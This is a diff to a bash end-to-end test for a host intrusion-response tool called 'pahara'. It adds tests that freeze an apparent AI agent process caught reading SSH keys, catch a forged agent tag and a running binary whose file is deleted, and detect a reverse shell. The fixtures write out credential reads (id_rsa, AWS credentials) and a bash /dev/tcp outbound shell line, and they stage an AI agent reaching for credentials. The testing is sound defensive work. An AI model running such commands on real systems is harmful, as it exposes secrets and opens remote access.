@@ -1,5 +1,6 @@
 #!/bin/bash
-# Responder end to end in a throwaway container with its own network (NET_ADMIN only inside it).
+# Responder end to end in a throwaway container with its own network (NET_ADMIN only inside it). Run with
+# --cap-add SYS_PTRACE, as the collector and responder units have (other users' /proc/PID/exe).
 set -u
 B=/opt/pahara; pass=0; fail=0
 ok() { echo "PASS $*"; pass=$((pass+1)); }; no() { echo "FAIL $*"; fail=$((fail+1)); }
@@ -61,4 +62,29 @@ printf 'type=SYSCALL msg=audit(1700000001.1:902): syscall=257 success=yes pid=7 
 sleep 20
 [ "$(grep -l "BREAK-IN SIGN" /out/* | wc -l)" = "$n1" ] && grep -q "(already responded: already isolated)" /out/* && ok "a second sign does not act again" || no "second response"
 $B release | grep -q lifted && ! nft list table inet pahara_isolate >/dev/null 2>&1 && out && ok "release restores the network" || no "release"
+# --- an AI agent reaching for a key: frozen with everything under it; resume lets it go
+mkdir -p /opt/bin; cp /bin/bash /opt/bin/claude
+su other -c '/opt/bin/claude -c "sleep 300 & wait"' >/dev/null 2>&1 &
+sleep 2; AP=$(pgrep -x claude | head -1); KID=$(pgrep -P "$AP" sleep | head -1)
+printf 'type=SYSCALL msg=audit(1700000002.1:903): arch=c000003e syscall=59 success=yes exit=0 ppid=%s pid=%s auid=1001 uid=1001 euid=1001 ses=4294967295 comm="cat" exe="/usr/bin/cat" tty=(none) key="exec"\ntype=EXECVE msg=audit(1700000002.1:903): argc=2 a0="cat" a1="/home/other/.ssh/id_rsa"\ntype=EOE msg=audit(1700000002.1:903):\n' "$AP" "$KID" >>/var/log/audit/audit.log
+sleep 6
+st() { awk '{print $3}' /proc/$1/stat 2>/dev/null; }
+[ "$(st $AP)" = T ] && [ "$(st $KID)" = T ] && ok "agent reading a key -> agent and its child frozen" || no "agent not frozen: $(st $AP)/$(st $KID) $(tail -2 /tmp/responder.log) $(grep AGENT /var/lib/pahara/watch/events.log | tail -1)"
+grep -q "AGENT STOPPED (reached for credentials" /var/lib/pahara/watch/events.log && ok "the freeze is reported with why" || no "no AGENT STOPPED alert"
+$B agents | grep -q "FROZEN" && ok "pahara agents shows it frozen" || no "pahara agents: $($B agents 2>&1 | head -5)"
+$B agents resume | grep -q "resumed claude" && [ "$(st $AP)" != T ] && ok "pahara agents resume lets it go" || no "resume: $(st $AP)"
+kill "$AP" "$KID" 2>/dev/null
+# a pid that isn't an agent is never touched
+sleep 300 & NP=$!
+printf 'type=SYSCALL msg=audit(1700000003.1:904): arch=c000003e syscall=59 success=yes exit=0 ppid=1 pid=%s auid=1001 uid=1001 euid=1001 comm="cat" exe="/usr/bin/cat" tty=(none) key="exec" pahara_agent=claude pahara_agent_pid=%s\ntype=EXECVE msg=audit(1700000003.1:904): argc=2 a0="cat" a1="/root/.aws/credentials"\ntype=EOE msg=audit(1700000003.1:904):\n' "$NP" "$NP" >>/var/log/audit/audit.log
+sleep 5
+[ "$(st $NP)" != T ] && ok "a forged agent tag cannot freeze a process that isn't an agent" || no "a non-agent was frozen"
+kill $NP 2>/dev/null
+# --- a program whose file is gone, and a shell driven over a connection it made
+cp /usr/bin/sleep /opt/fl; /opt/fl 300 & FP=$!; sleep 1; rm /opt/fl
+bash -c 'exec 0<>/dev/tcp/1.1.1.1/80; sleep 60; :' 2>/dev/null & RP=$!   # ':' keeps bash from exec-ing sleep
+sleep 5
+grep -q "PROGRAM RUNNING WITHOUT A FILE.*pid $FP" /var/lib/pahara/watch/events.log && ok "deleted program still running -> alert" || no "fileless program not seen"
+grep -q "BREAK-IN SIGN: reverse shell" /var/lib/pahara/watch/events.log && grep -rq "1.1.1.1:80" /out && ok "shell on an outbound connection -> reverse shell, a break-in sign" || no "reverse shell not seen: $(grep -ai 'shell\|break-in' /var/lib/pahara/watch/events.log | tail -4)"
+kill $FP $RP 2>/dev/null
 echo "== $pass passed, $fail failed"; [ $fail = 0 ] || { echo "--- responder"; tail -5 /tmp/responder.log; echo "--- analyzer"; tail -5 /tmp/analyzer.log; exit 1; }
